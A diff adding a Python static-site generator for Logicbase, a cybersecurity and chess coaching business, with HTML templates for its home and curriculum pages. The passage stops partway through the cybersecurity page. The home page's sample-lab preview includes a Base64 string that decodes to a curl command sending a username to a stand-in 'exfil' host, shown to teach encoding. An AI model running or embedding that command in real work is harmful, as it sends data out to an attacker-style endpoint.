@@ -1,0 +1,1707 @@
+#!/usr/bin/env python3
+"""build_site.py: Generate the static multi-page Logicbase website (https://baselogic.dev/).
+
+Produces 10 clean, accessible, SEO-structured HTML pages + sitemap.xml + robots.txt
+with shared header navigation, footer, Open Graph metadata, and JSON-LD schema.
+
+Usage:
+    python3 _build/build_site.py
+"""
+from __future__ import annotations
+
+import json
+import os
+from datetime import date
+
+SITE_DIR = os.path.dirname(os.path.dirname(os.path.abspath(__file__)))
+BASE_URL = "https://baselogic.dev"
+TODAY_ISO = date.today().isoformat()
+
+
+def _logo_picture(fetch_high: bool = False) -> str:
+    prio = ' fetchpriority="high"' if fetch_high else ""
+    return (
+        f'<picture>'
+        f'<source srcset="assets/logicbase-logo.webp" type="image/webp" />'
+        f'<img src="assets/logicbase-logo-sm.png" alt="Logicbase Software &amp; Education Logo" '
+        f'class="brand-logo" width="198" height="96"{prio} />'
+        f"</picture>"
+    )
+
+
+def _nav_current(slug: str, target: str) -> str:
+    return ' aria-current="page"' if slug == target else ""
+
+
+def _render_header(slug: str) -> str:
+    courses_active = slug in {"courses.html", "cybersecurity.html", "isc2-cc.html", "chess-and-strategy.html"}
+    return f"""  <a href="#main-content" class="skip-link">Skip to main content</a>
+
+  <header class="nav-shell">
+    <div class="container nav">
+      <div class="brand">
+        <a href="index.html" aria-label="Logicbase Home">
+          {_logo_picture(fetch_high=True)}
+        </a>
+        <span class="sr-only">Logicbase Software &amp; 1-to-1 Education</span>
+      </div>
+
+      <button type="button" class="nav-toggle" aria-label="Toggle navigation menu">
+        <span></span><span></span><span></span>
+      </button>
+
+      <nav class="nav-links" aria-label="Primary Navigation">
+        <a href="index.html"{_nav_current(slug, "index.html")}>Home</a>
+
+        <div class="nav-dropdown">
+          <button type="button" class="nav-dropdown-trigger" aria-expanded="false" aria-controls="courses-dropdown">
+            1-to-1 Courses <span aria-hidden="true">&#9662;</span>
+          </button>
+          <ul id="courses-dropdown" class="nav-dropdown-menu" hidden>
+            <li><a href="courses.html"{_nav_current(slug, "courses.html")}>All 1-to-1 Courses</a></li>
+            <li><a href="cybersecurity.html"{_nav_current(slug, "cybersecurity.html")}>Cybersecurity &amp; Networking</a></li>
+            <li><a href="isc2-cc.html"{_nav_current(slug, "isc2-cc.html")}>ISC2 CC Exam Prep (23 Labs)</a></li>
+            <li><a href="chess-and-strategy.html"{_nav_current(slug, "chess-and-strategy.html")}>Chess, Board Games &amp; Kids</a></li>
+          </ul>
+        </div>
+
+        <a href="track-selector.html"{_nav_current(slug, "track-selector.html")}>Track Matcher</a>
+        <a href="software.html"{_nav_current(slug, "software.html")}>Software Studio</a>
+        <a href="about.html"{_nav_current(slug, "about.html")}>About</a>
+        <a href="contact.html"{_nav_current(slug, "contact.html")}>Contact</a>
+        <a class="pill pill-primary" href="contact.html?topic=cyber">Book 45-Min Trial</a>
+        <button type="button" id="theme-toggle" class="btn btn-ghost" aria-label="Toggle Dark Mode">🌙</button>
+      </nav>
+    </div>
+  </header>"""
+
+
+FOOTER_HTML = """  <footer class="footer">
+    <div class="container footer-grid">
+      <div>
+        <p class="brand-name">Logicbase Software &amp; Educational Services</p>
+        <p class="small">Global 1-to-1 lab-first technical coaching &amp; dependable custom software engineering.</p>
+      </div>
+
+      <div class="footer-links" aria-label="Programs">
+        <a href="cybersecurity.html">Cybersecurity Academy</a>
+        <a href="isc2-cc.html">ISC2 CC Exam Prep</a>
+        <a href="track-selector.html">Career Track Matcher</a>
+        <a href="chess-and-strategy.html">Chess &amp; Strategy</a>
+      </div>
+
+      <div class="footer-links" aria-label="Studio &amp; Downloads">
+        <a href="courses.html">All 1-to-1 Courses</a>
+        <a href="software.html">Software Studio</a>
+        <a href="downloads/LogicBase_1to1_Programme_and_Pricing_Guide.pdf" target="_blank" rel="noopener">Programme PDF</a>
+        <a href="contact.html">Book Trial / Contact</a>
+      </div>
+    </div>
+
+    <p class="small copyright">&copy; 2026 Logicbase Software &amp; Educational Services &middot; Worldwide 1-to-1 Delivery via Webcam</p>
+  </footer>"""
+
+
+def _render_page(
+    *,
+    slug: str,
+    title: str,
+    description: str,
+    body_html: str,
+    schemas: list[dict] | None = None,
+    extra_scripts: str = "",
+    robots: str = "index, follow",
+) -> str:
+    canonical = f"{BASE_URL}/" if slug == "index.html" else f"{BASE_URL}/{slug}"
+    schema_tags = ""
+    if schemas:
+        blocks = [
+            f'  <script type="application/ld+json">\n{json.dumps(s, ensure_ascii=False, indent=2)}\n  </script>'
+            for s in schemas
+        ]
+        schema_tags = "\n" + "\n".join(blocks)
+
+    canonical_tag = "" if slug == "404.html" else f'  <link rel="canonical" href="{canonical}" />\n'
+    return f"""<!DOCTYPE html>
+<html lang="en">
+<head>
+  <meta charset="UTF-8" />
+  <meta name="viewport" content="width=device-width, initial-scale=1.0" />
+  <meta name="color-scheme" content="light dark" />
+  <meta name="robots" content="{robots}" />
+  <title>{title}</title>
+{canonical_tag}  <link rel="icon" type="image/png" href="logicbase-logo.png" />
+  <meta name="description" content="{description}" />
+  <meta property="og:type" content="website" />
+  <meta property="og:title" content="{title}" />
+  <meta property="og:description" content="{description}" />
+  <meta property="og:url" content="{canonical}" />
+  <meta property="og:image" content="{BASE_URL}/logicbase-logo.png" />
+  <meta name="twitter:card" content="summary_large_image" />
+  <link rel="preconnect" href="https://fonts.googleapis.com" />
+  <link rel="preconnect" href="https://fonts.gstatic.com" crossorigin />
+  <link href="https://fonts.googleapis.com/css2?family=Manrope:wght@400;500;600;700&family=Space+Grotesk:wght@500;600&display=swap" rel="stylesheet" />
+  <link rel="stylesheet" href="styles.css" />{schema_tags}
+</head>
+<body>
+{_render_header(slug)}
+
+  <main id="main-content" tabindex="-1">
+{body_html}
+  </main>
+
+{FOOTER_HTML}
+
+  <script src="script.js"></script>
+{extra_scripts}
+</body>
+</html>
+"""
+
+
+def _breadcrumb(name: str, slug: str) -> dict:
+    items = [
+        {"@type": "ListItem", "position": 1, "name": "Home", "item": f"{BASE_URL}/"},
+    ]
+    if slug != "index.html":
+        items.append({"@type": "ListItem", "position": 2, "name": name, "item": f"{BASE_URL}/{slug}"})
+    return {"@context": "https://schema.org", "@type": "BreadcrumbList", "itemListElement": items}
+
+
+# ---------------------------------------------------------------------------
+# 1. HOME PAGE (index.html)
+# ---------------------------------------------------------------------------
+def page_index() -> str:
+    schemas = [
+        {
+            "@context": "https://schema.org",
+            "@type": "EducationalOrganization",
+            "name": "Logicbase Software & Educational Services",
+            "url": f"{BASE_URL}/",
+            "logo": f"{BASE_URL}/logicbase-logo.png",
+            "email": "admin@baselogic.dev",
+            "description": "Worldwide 1-to-1 lab-first cybersecurity, networking, and strategy coaching alongside custom backend and EdTech software engineering.",
+            "areaServed": "Worldwide",
+            "founder": {"@type": "Person", "name": "Adewale", "jobTitle": "Software Engineer & Cybersecurity Educator"},
+        },
+        {
+            "@context": "https://schema.org",
+            "@type": "WebSite",
+            "name": "Logicbase",
+            "url": f"{BASE_URL}/",
+        },
+    ]
+    body = """    <section id="hero" class="hero section">
+      <div class="container hero-grid">
+        <div class="hero-copy reveal">
+          <p class="eyebrow">Global 1-to-1 Lab-First Academy + Software Studio</p>
+          <h1>Master cybersecurity through live labs. Ship dependable software.</h1>
+          <p class="lede">Two core crafts built to one standard: <strong>strictly 1-to-1, hands-on technical coaching</strong> (zero group cohorts, zero dry slide marathons) and <strong>production-grade software engineering</strong>. Drive real investigations in Kali Linux, Wireshark, Packet Tracer &amp; Python over live screen share from anywhere in the world.</p>
+
+          <div class="cta">
+            <a class="btn btn-primary" href="cybersecurity.html">Explore Cybersecurity Academy</a>
+            <a class="btn btn-orange" href="contact.html?topic=cyber">Book 45-Min Hands-On Trial</a>
+          </div>
+
+          <div class="hero-meta">
+            <span>Zero Group Cohorts</span>
+            <span class="badge-orange">100% Free Local Labs</span>
+            <span>7 Career Specialisations</span>
+            <span class="badge-orange">Chess &amp; Strategy Since 2015</span>
+          </div>
+        </div>
+
+        <div class="hero-visual reveal">
+          <div class="lab-peek" id="lab-peek" aria-label="Interactive sample lab preview">
+            <div class="lab-peek-head">
+              <span class="lab-peek-title">Live Trial Preview &middot; Click a Clue</span>
+              <div class="lab-peek-tabs" role="tablist" aria-label="Sample security lab previews">
+                <button type="button" class="lab-tab-btn" role="tab" id="lab-t1" aria-selected="true" aria-controls="lab-p1">1. Magic Bytes</button>
+                <button type="button" class="lab-tab-btn" role="tab" id="lab-t2" aria-selected="false" aria-controls="lab-p2">2. Base64 Script</button>
+                <button type="button" class="lab-tab-btn" role="tab" id="lab-t3" aria-selected="false" aria-controls="lab-p3">3. Auth Triage</button>
+              </div>
+            </div>
+
+            <div class="lab-peek-panel" role="tabpanel" id="lab-p1" aria-labelledby="lab-t1">
+              <pre>$ head -c 8 Q4_Invoice_Urgent.pdf | xxd
+00000000: 4d5a 9000 0300 0000   MZ......  &lt;-- Windows .exe!
+# Expected real PDF header: 2550 4446 (%PDF)</pre>
+              <p><strong>Day 0 skill:</strong> Learners spot disguised malware by inspecting raw hex headers rather than trusting filenames.</p>
+            </div>
+
+            <div class="lab-peek-panel" role="tabpanel" id="lab-p2" aria-labelledby="lab-t2" hidden>
+              <pre>$ echo "Y3VybCBodHRwczovL3BheS16dW1hLXNlY3VyZS5leGFtcGxlL2V4ZmlsP3VzZXI9YWRtaW4=" | base64 -d
+curl https://pay-zuma-secure.example/exfil?user=admin</pre>
+              <p><strong>Encoding vs Encryption:</strong> Students decode live payloads themselves to understand why Base64 offers zero secrecy.</p>
+            </div>
+
+            <div class="lab-peek-panel" role="tabpanel" id="lab-p3" aria-labelledby="lab-t3" hidden>
+              <pre>03:11:04 UTC  FAILED   t.okafor   185.220.101.47  (x6 bursts)
+03:14:09 UTC  SUCCESS  t.okafor   185.220.101.47  &lt;-- Compromised!</pre>
+              <p><strong>Hands-on investigation:</strong> Solve this exact 3-clue zero-install mini breach yourself during your 45-minute trial call.</p>
+            </div>
+
+            <div style="margin-top: 14px; display:flex; gap:10px; flex-wrap:wrap; align-items:center; justify-content:space-between;">
+              <a class="link" style="color:#7dd3fc;" href="track-selector.html">Match your career track (2 mins) &rarr;</a>
+              <a class="link" style="color:#ffd166;" href="contact.html?topic=cyber">Try it live with Adewale &rarr;</a>
+            </div>
+          </div>
+        </div>
+      </div>
+    </section>
+
+    <section class="metrics-bar" aria-label="Academy highlights">
+      <div class="container metrics-grid">
+        <div class="metric-item"><strong>114</strong><span>Custom Lab Sessions</span></div>
+        <div class="metric-item"><strong>7 Tracks</strong><span>Role Specialisations</span></div>
+        <div class="metric-item"><strong>23 Labs</strong><span>ISC2 CC Cherry-Picked</span></div>
+        <div class="metric-item"><strong>1-to-1</strong><span>Zero Group Cohorts</span></div>
+        <div class="metric-item"><strong>Since 2015</strong><span>Private Mentorship</span></div>
+      </div>
+    </section>
+
+    <section class="section alt">
+      <div class="container">
+        <div class="section-header reveal">
+          <p class="eyebrow">Explore Logicbase</p>
+          <h2>Four specialised pillars under one roof.</h2>
+          <p class="lede">Every offering has its own dedicated roadmap, lab philosophy, and direct path to start.</p>
+        </div>
+
+        <div class="track-grid">
+          <div class="track-card reveal">
+            <span class="status-badge available">Flagship &middot; 1-to-1</span>
+            <h3>Cybersecurity, Networking &amp; Linux</h3>
+            <p>Go from zero technical experience (or uni IT basics) to practitioner capability across DFIR, SOC, Network Security, Pentesting, AppSec, Cloud, or GRC.</p>
+            <ul class="feature-benefits">
+              <li>100% free local labs (Kali, Wireshark, Packet Tracer)</li>
+              <li>Branded offline PDF handouts &amp; quizzes every class</li>
+              <li>72–81 session career roadmaps + capstones</li>
+            </ul>
+            <p style="margin-top:16px;"><a class="link" href="cybersecurity.html">View full curriculum &amp; labs &rarr;</a></p>
+          </div>
+
+          <div class="track-card reveal">
+            <span class="status-badge available">Certification &middot; 23 Labs</span>
+            <h3>ISC2 CC Exam Prep Path</h3>
+            <p>A dedicated 23-session cherry-picked path aligned 100% to all five official ISC2 CC exam domains through live hands-on labs instead of cramming.</p>
+            <ul class="feature-benefits">
+              <li>Covers all 5 official exam weights cleanly</li>
+              <li>Optional +7 session Networking pre-sprint</li>
+              <li>Full credit into any career track later</li>
+            </ul>
+            <p style="margin-top:16px;"><a class="link" href="isc2-cc.html">Explore 23-session syllabus &rarr;</a></p>
+          </div>
+
+          <div class="track-card reveal">
+            <span class="status-badge available">Active Since 2015 &middot; 1-to-1</span>
+            <h3>Chess, Board Games &amp; Young Learners</h3>
+            <p>Private coaching in Chess Mastery, Scrabble strategy, logical reasoning, digital literacy, and beginner coding for ages 6+ and adult thinkers.</p>
+            <ul class="feature-benefits">
+              <li>Tactics, endgames &amp; tournament readiness</li>
+              <li>Visible progress updates shared with parents</li>
+              <li>Builds analytical discipline for STEM &amp; cyber</li>
+            </ul>
+            <p style="margin-top:16px;"><a class="link" href="chess-and-strategy.html">Explore Chess &amp; Kids 1-to-1 &rarr;</a></p>
+          </div>
+
+          <div class="track-card reveal">
+            <span class="status-badge available">Engineering Studio &middot; B2B</span>
+            <h3>Software, APIs &amp; Cloud Builds</h3>
+            <p>Custom web applications, backend APIs, secure cloud deployments, and offline/online assessment platforms engineered with clean architecture.</p>
+            <ul class="feature-benefits">
+              <li>API-first architecture &amp; PostgreSQL data layers</li>
+              <li>Threat modelling &amp; secure CI/CD baked in</li>
+              <li>Custom EdTech &amp; interactive lab tooling</li>
+            </ul>
+            <p style="margin-top:16px;"><a class="link" href="software.html">Explore Software Studio &rarr;</a></p>
+          </div>
+        </div>
+
+        <div class="education-cta reveal">
+          <h4>New Technical 1-to-1 Courses Coming Soon</h4>
+          <p>The exact same lab-first 1-to-1 methodology is expanding into dedicated courses for <strong>Software Engineering &amp; Backend</strong>, <strong>Python Programming</strong>, and <strong>JavaScript &amp; Modern Web</strong>.</p>
+          <div class="cta" style="justify-content:center;">
+            <a class="btn btn-primary" href="courses.html">Browse Full Course Catalogue</a>
+            <a class="btn btn-ghost" href="track-selector.html">Take 2-Min Cyber Track Matcher</a>
+          </div>
+        </div>
+      </div>
+    </section>
+
+    <section class="section">
+      <div class="container">
+        <div class="section-header reveal">
+          <p class="eyebrow eyebrow-orange">How Learning Works Here</p>
+          <h2>No crowded groups. No paywalled sandboxes.</h2>
+          <p class="lede">Every 90-minute 1-to-1 session follows one proven four-step coaching rhythm.</p>
+        </div>
+
+        <div class="rhythm-strip reveal">
+          <div class="rhythm-step">
+            <strong>1. See It Clearly</strong>
+            <span>Everyday analogies and clean diagrams first—we never throw raw acronyms before the concept clicks.</span>
+          </div>
+          <div class="rhythm-step">
+            <strong>2. Watch It Live</strong>
+            <span>A crisp demonstration inspecting real packet captures, logs, certificates, or virtual switches.</span>
+          </div>
+          <div class="rhythm-step">
+            <strong>3. Drive the Tools Live</strong>
+            <span>You share your screen and run every command yourself with calm 1-to-1 debugging and guidance.</span>
+          </div>
+          <div class="rhythm-step">
+            <strong>4. Practise Solo</strong>
+            <span>Download your offline PDF cheat sheet, lab files, and self-check quiz reviewed on your next call.</span>
+          </div>
+        </div>
+
+        <div class="downloads-grid reveal" style="margin-top:32px;">
+          <a class="download-card" href="downloads/LogicBase_1to1_Programme_and_Pricing_Guide.pdf" target="_blank" rel="noopener">
+            <span class="dl-tag">Free PDF &middot; 3 Pages</span>
+            <strong>Programme &amp; Pricing Guide</strong>
+            <span class="small">Full 5-tier pathway, flexible entry bundles, monthly pacing, and complete track matrix.</span>
+            <span class="link">Open PDF &rarr;</span>
+          </a>
+          <a class="download-card" href="downloads/00_Roadmaps_Overview.pdf" target="_blank" rel="noopener">
+            <span class="dl-tag">Free PDF &middot; Visual Map</span>
+            <strong>All 8 Career Tracks Overview</strong>
+            <span class="small">Compare session counts, live hours, capstones, and core prerequisites across tracks.</span>
+            <span class="link">Open PDF &rarr;</span>
+          </a>
+          <a class="download-card" href="downloads/09_ISC2_CC_Exam_Prep_Path.pdf" target="_blank" rel="noopener">
+            <span class="dl-tag">Free PDF &middot; 23 Sessions</span>
+            <strong>ISC2 CC Exam Prep Syllabus</strong>
+            <span class="small">100% domain-aligned lab schedule + exam format facts and ISC2 Code of Ethics Canons.</span>
+            <span class="link">Open PDF &rarr;</span>
+          </a>
+          <a class="download-card download-highlight" href="contact.html?topic=cyber">
+            <span class="dl-tag">Live 45-Min Call</span>
+            <strong>Book Your Hands-On Trial</strong>
+            <span class="small">Local (Nigeria) &amp; global (UK/US/CA/EU) timezones supported. Zero installs required.</span>
+            <span class="link">Schedule Trial &rarr;</span>
+          </a>
+        </div>
+      </div>
+    </section>"""
+    return _render_page(
+        slug="index.html",
+        title="Logicbase | 1-to-1 Hands-On Cybersecurity Coaching & Software Studio",
+        description="Worldwide 1-to-1 lab-first Cybersecurity, Networking, ISC2 CC Prep & Chess coaching plus custom software engineering. Zero group cohorts; free local labs.",
+        body_html=body,
+        schemas=schemas,
+    )
+
+
+# ---------------------------------------------------------------------------
+# 2. CYBERSECURITY ACADEMY (cybersecurity.html)
+# ---------------------------------------------------------------------------
+def page_cybersecurity() -> str:
+    schemas = [
+        {
+            "@context": "https://schema.org",
+            "@type": "Course",
+            "name": "Logicbase 1-to-1 Cybersecurity: Zero to Specialised Practitioner",
+            "description": "114-session hands-on, lab-first 1-to-1 cybersecurity programme spanning Foundations, Technical Core, Applied Defence, 7 Career Specialisations, and Portfolio Capstones.",
+            "provider": {"@type": "Organization", "name": "Logicbase Software & Educational Services", "url": f"{BASE_URL}/"},
+            "courseMode": "online",
+            "educationalLevel": "Beginner to Mid-Level",
+        },
+        _breadcrumb("Cybersecurity Academy", "cybersecurity.html"),
+    ]
+    body = """    <section class="page-hero">
+      <div class="container">
+        <nav class="breadcrumb" aria-label="Breadcrumb">
+          <a href="index.html">Home</a> <span aria-hidden="true">/</span>
+          <a href="courses.html">1-to-1 Courses</a> <span aria-hidden="true">/</span>
+          <span>Cybersecurity Academy</span>
+        </nav>
+        <span class="status-badge available">Flagship Programme &middot; Strictly 1-to-1 &middot; Zero Group Cohorts</span>
+        <h1>Cybersecurity, Networking &amp; Linux — Built Around Real Labs</h1>
+        <p class="lede">Start from absolute zero (or skip proven fundamentals) and progress through a structured, offline-first curriculum of 114 labs—culminating in 1 of 7 job-aligned specialisations and an end-to-end capstone portfolio.</p>
+        <div class="cta">
+          <a class="btn btn-orange" href="contact.html?topic=cyber">Book 45-Min Hands-On Trial</a>
+          <a class="btn btn-primary" href="track-selector.html">Take 2-Min Track Matcher</a>
+          <a class="btn btn-ghost" href="downloads/00_Roadmaps_Overview.pdf" target="_blank" rel="noopener">Download Roadmap PDF</a>
+        </div>
+      </div>
+    </section>
+
+    <section class="section">
+      <div class="container">
+        <div class="section-header reveal">
+          <p class="eyebrow">Full Curriculum Transparency</p>
+          <h2>5 Tiers, 23 Modules — Inspect Everything Inside</h2>
+          <p class="lede">We never hide what you will actually learn. Switch through all 5 programme tiers below to inspect every module and lab tool.</p>
+        </div>
+
+        <div class="tier-tabs" id="tier-tabs" role="tablist" aria-label="Curriculum Tiers">
+          <button type="button" class="tier-tab-btn" role="tab" id="tbtn-1" aria-selected="true" aria-controls="tpanel-1">Tier 1: Foundations (M00–M04 · 20)</button>
+          <button type="button" class="tier-tab-btn" role="tab" id="tbtn-2" aria-selected="false" aria-controls="tpanel-2">Tier 2: Technical Core (M05–M09 · 20)</button>
+          <button type="button" class="tier-tab-btn" role="tab" id="tbtn-3" aria-selected="false" aria-controls="tpanel-3">Tier 3: Applied Defence (M10–M14 · 19)</button>
+          <button type="button" class="tier-tab-btn" role="tab" id="tbtn-4" aria-selected="false" aria-controls="tpanel-4">Tier 4: 7 Specialisations (M15–M21 · 52)</button>
+          <button type="button" class="tier-tab-btn" role="tab" id="tbtn-5" aria-selected="false" aria-controls="tpanel-5">Tier 5: Capstones &amp; Career (M22 · 3)</button>
+        </div>
+
+        <div class="tier-panel" role="tabpanel" id="tpanel-1" aria-labelledby="tbtn-1">
+          <div class="module-grid">
+            <div class="module-card"><span class="module-code">M00 &middot; 4 Sessions</span><h4>Welcome to Tech &amp; Lab Setup</h4><p>Laptop readiness, WSL2/Kali installation, CPU/RAM/F-D-E cycle, binary &amp; hex encoding, Magic Bytes (<code>xxd</code>/<code>file</code>), VM isolation.</p></div>
+            <div class="module-card"><span class="module-code">M01 &middot; 3 Sessions</span><h4>Operating Systems Demystified</h4><p>Kernel vs User Space (<code>strace</code>), PID/PPID process trees, virtual memory, partitions &amp; recovering deleted files from disk images.</p></div>
+            <div class="module-card"><span class="module-code">M02 &middot; 6 Sessions</span><h4>Computer Networking From Scratch</h4><p>LAN/WAN, OSI &amp; TCP/IP, ARP/MAC tables, effortless IPv4 subnetting &amp; NAT, TCP vs UDP in Wireshark, DHCP/DNS in Packet Tracer.</p></div>
+            <div class="module-card"><span class="module-code">M03 &middot; 3 Sessions</span><h4>How Web &amp; Applications Work</h4><p>HTTP request/response anatomy, cookies &amp; sessions, 3-tier REST APIs (JSON), and writing SQL queries against SQLite.</p></div>
+            <div class="module-card"><span class="module-code">M04 &middot; 4 Sessions</span><h4>Cybersecurity Foundations &amp; Law</h4><p>CIA/DAD, AAA &amp; Non-Repudiation, Defence-in-Depth, Least Privilege, Threat Actors, Control Matrices &amp; strict Authorised Ethics.</p></div>
+          </div>
+        </div>
+
+        <div class="tier-panel" role="tabpanel" id="tpanel-2" aria-labelledby="tbtn-2" hidden>
+          <div class="module-grid">
+            <div class="module-card"><span class="module-code">M05 &middot; 5 Sessions</span><h4>Linux for Security Practitioners</h4><p>Shell &amp; FHS navigation, log slicing pipes (<code>grep/awk/sort</code>), users &amp; SUID auditing, cron persistence, SSH &amp; <code>ufw</code> hardening.</p></div>
+            <div class="module-card"><span class="module-code">M06 &middot; 4 Sessions</span><h4>Windows Internals &amp; Active Directory</h4><p>Core Windows process trees, NTFS ACLs, Registry autostart hives, PowerShell log triage, Event IDs (<code>4624/4625/4688</code>) &amp; Kerberos/AD.</p></div>
+            <div class="module-card"><span class="module-code">M07 &middot; 4 Sessions</span><h4>Bash &amp; Python Automation</h4><p>Bash scripts, Python loops &amp; dictionaries, Regex IOC extractors, <code>hashlib</code> verification, TCP sockets &amp; HTTP threat-intel API scripts.</p></div>
+            <div class="module-card"><span class="module-code">M08 &middot; 4 Sessions</span><h4>Applied Cryptography, PKI &amp; TLS 1.3</h4><p>Hashing vs salting, AES modes (ECB vs CBC/GCM), RSA/ECC digital signatures, X.509 certificates, Root/Intermediate CAs &amp; TLS inspection.</p></div>
+            <div class="module-card"><span class="module-code">M09 &middot; 3 Sessions</span><h4>Identity &amp; Access Management (IAM)</h4><p>MFA resilience (FIDO2/TOTP vs SMS), SSO/OAuth 2.0/OIDC &amp; JWTs, DAC/MAC/RBAC/ABAC, Privileged Access (PAM) &amp; Zero Trust.</p></div>
+          </div>
+        </div>
+
+        <div class="tier-panel" role="tabpanel" id="tpanel-3" aria-labelledby="tbtn-3" hidden>
+          <div class="module-grid">
+            <div class="module-card"><span class="module-code">M10 &middot; 5 Sessions</span><h4>Network Security &amp; Perimeters</h4><p>802.1Q VLAN segmentation &amp; DMZs in Packet Tracer, ACLs vs Stateful NGFWs, VPNs (WireGuard/IPsec), Suricata IDS rules &amp; L2 switch hardening.</p></div>
+            <div class="module-card"><span class="module-code">M11 &middot; 4 Sessions</span><h4>Threats, Kill Chain &amp; MITRE ATT&amp;CK</h4><p>Malware families &amp; LotL beacons, raw <code>.eml</code> phishing &amp; SPF/DKIM/DMARC triage, Cyber Kill Chain, ATT&amp;CK mapping &amp; Pyramid of Pain.</p></div>
+            <div class="module-card"><span class="module-code">M12 &middot; 3 Sessions</span><h4>Vulnerability Management</h4><p>Authorised local Nmap service discovery, CVE/CWE/CVSS v3.1+v4.0 + EPSS &amp; CISA KEV triage, CIS compliance baselines &amp; virtual patching.</p></div>
+            <div class="module-card"><span class="module-code">M13 &middot; 4 Sessions</span><h4>Logging, Detection &amp; Mini-SIEM</h4><p>Multi-source UTC log normalisation, Windows Sysmon IDs (<code>1/3/11/22</code>) &amp; auditd, Sigma YAML rules on a local SQLite SIEM &amp; SOC triage.</p></div>
+            <div class="module-card"><span class="module-code">M14 &middot; 3 Sessions</span><h4>Incident Response &amp; Continuity</h4><p>SANS PICERL &amp; NIST 800-61r3 containment drills, RFC 3227 Order of Volatility &amp; Chain of Custody, BCP/DRP, RPO/RTO &amp; 3-2-1-1-0 backups.</p></div>
+          </div>
+        </div>
+
+        <div class="tier-panel" role="tabpanel" id="tpanel-4" aria-labelledby="tbtn-4" hidden>
+          <div class="module-grid">
+            <div class="module-card"><span class="module-code">M15 &middot; 11 Sessions</span><h4>Digital Forensics &amp; Deep IR</h4><p>Forensic imaging, Timeline/$MFT carving, Registry/Prefetch/Amcache forensics, Volatility 3 memory triage, PCAP carving &amp; static/dynamic triage.</p></div>
+            <div class="module-card"><span class="module-code">M16 &middot; 7 Sessions</span><h4>Enterprise Network Security</h4><p>Enterprise DMZ architecture, dynamic ACLs &amp; zone-based policy, IPSec VPNs, DNS/BGP security, TLS decryption tradeoffs &amp; Zero-Trust NAC.</p></div>
+            <div class="module-card"><span class="module-code">M17 &middot; 9 Sessions</span><h4>Authorised Security Testing</h4><p>Written RoE &amp; scoping, passive OSINT, active local enumeration, safe vulnerability validation, Windows/Linux privilege audit &amp; executive reporting.</p></div>
+            <div class="module-card"><span class="module-code">M18 &middot; 8 Sessions</span><h4>Web &amp; API AppSec (OWASP 2025)</h4><p>Access control/IDOR, SQL/command injection patching, XSS/CSRF/SSRF, authentication/JWT engineering, GraphQL/REST API security &amp; Secure SDLC.</p></div>
+            <div class="module-card"><span class="module-code">M19 &middot; 6 Sessions</span><h4>Cloud, Containers &amp; DevSecOps</h4><p>Shared Responsibility, IAM least privilege, VPC/storage hardening, rootless Docker, Kubernetes security posture, Terraform IaC auditing &amp; CloudTrail logs.</p></div>
+            <div class="module-card"><span class="module-code">M20 &middot; 6 Sessions</span><h4>GRC, Risk, Audits &amp; Privacy</h4><p>Policy pyramids, SLE/ARO/ALE risk maths, NIST CSF 2.0 &amp; ISO 27001 SoA, PCI DSS v4.0, NDPA/GDPR DPIAs, vendor TPRM &amp; 5-C IT auditing.</p></div>
+            <div class="module-card"><span class="module-code">M21 &middot; 5 Sessions</span><h4>Advanced SOC &amp; Threat Hunting</h4><p>Hypothesis-driven hunts, LotL &amp; persistence hunting, Kerberos/AD credential abuse telemetry, high-fidelity Sigma engineering &amp; SOAR playbooks.</p></div>
+          </div>
+        </div>
+
+        <div class="tier-panel" role="tabpanel" id="tpanel-5" aria-labelledby="tbtn-5" hidden>
+          <div class="module-grid">
+            <div class="module-card"><span class="module-code">M22-S01 &middot; Capstone Part 1</span><h4>Live Track Simulation &amp; Evidence Triage</h4><p>Track-specific capstone environment (<em>Midnight Ledger, Silent Beacon, Fortress Zuma, Red Shield, Iron Vault, Nimbus Guard, or Trust Anchor</em>).</p></div>
+            <div class="module-card"><span class="module-code">M22-S02 &middot; Capstone Part 2</span><h4>Executive Brief, Sanitisation &amp; Portfolio</h4><p>Redact sensitive lab artifacts cleanly, verify cryptographic evidence hashes, and deliver an executive debrief like a real practitioner.</p></div>
+            <div class="module-card"><span class="module-code">M22-S03 &middot; Career Launch</span><h4>GitHub Portfolio, CV &amp; Mock Interview</h4><p>Structure a recruiter-ready GitHub portfolio, STAR interview stories, CV bullet verification, and realistic technical panel mock interviews.</p></div>
+          </div>
+        </div>
+      </div>
+    </section>
+
+    <section class="section alt">
+      <div class="container">
+        <div class="section-header reveal">
+          <p class="eyebrow">8 Career Specialisations</p>
+          <h2>Shared Core + Role-Tailored Specialisation</h2>
+          <p class="lede">Every learner builds the exact same 59-session Core (M00–M14) before branching—so you never need to guess blindly on Day 1.</p>
+        </div>
+
+        <div class="role-grid reveal">
+          <div class="role-card"><span class="role-tag">[DFIR] &middot; 81 Sessions</span><h4>DFIR Engineer</h4><p class="small">121.5 live hrs &middot; Capstone: <em>Operation Midnight Ledger</em></p></div>
+          <div class="role-card"><span class="role-tag">[SOC] &middot; 80 Sessions</span><h4>SOC Analyst &amp; Threat Hunter</h4><p class="small">120.0 live hrs &middot; Capstone: <em>Operation Silent Beacon</em></p></div>
+          <div class="role-card"><span class="role-tag">[PEN] &middot; 79 Sessions</span><h4>Authorised Penetration Tester</h4><p class="small">118.5 live hrs &middot; Capstone: <em>Operation Red Shield</em></p></div>
+          <div class="role-card"><span class="role-tag">[APPSEC] &middot; 75 Sessions</span><h4>Web &amp; API AppSec Engineer</h4><p class="small">112.5 live hrs &middot; Capstone: <em>Operation Iron Vault</em></p></div>
+          <div class="role-card"><span class="role-tag">[NET] &middot; 74 Sessions</span><h4>Network Security Engineer</h4><p class="small">111.0 live hrs &middot; Capstone: <em>Operation Fortress Zuma</em></p></div>
+          <div class="role-card"><span class="role-tag">[CLD] &middot; 74 Sessions</span><h4>Cloud &amp; DevSecOps Security</h4><p class="small">111.0 live hrs &middot; Capstone: <em>Operation Nimbus Guard</em></p></div>
+          <div class="role-card"><span class="role-tag">[GRC] &middot; 72 Sessions</span><h4>GRC &amp; Privacy Analyst</h4><p class="small">108.0 live hrs &middot; Capstone: <em>Operation Trust Anchor</em></p></div>
+          <div class="role-card"><span class="role-tag">[FULL] &middot; 114 Sessions</span><h4>Full All-Access Programme</h4><p class="small">171.0 live hrs &middot; Mastery across all 7 branches + Capstone</p></div>
+        </div>
+
+        <div class="education-cta reveal">
+          <h4>Public Downloads &amp; Pricing Transparency</h4>
+          <p>Download the complete PDF roadmaps below, or ask for a tailored local (NGN) or international (USD / GBP) schedule during your 45-minute trial call.</p>
+          <div class="cta" style="justify-content:center;">
